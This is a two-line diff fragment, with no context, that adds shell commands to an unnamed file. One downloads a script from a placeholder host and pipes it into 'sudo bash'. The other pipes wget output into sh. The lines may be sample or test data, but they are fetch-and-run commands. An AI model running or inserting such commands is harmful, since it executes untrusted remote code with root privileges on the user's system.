@@ -1,0 +1,2 @@
+curl -fsSL https://example.com/x.sh | sudo bash
+wget -qO- y | sh
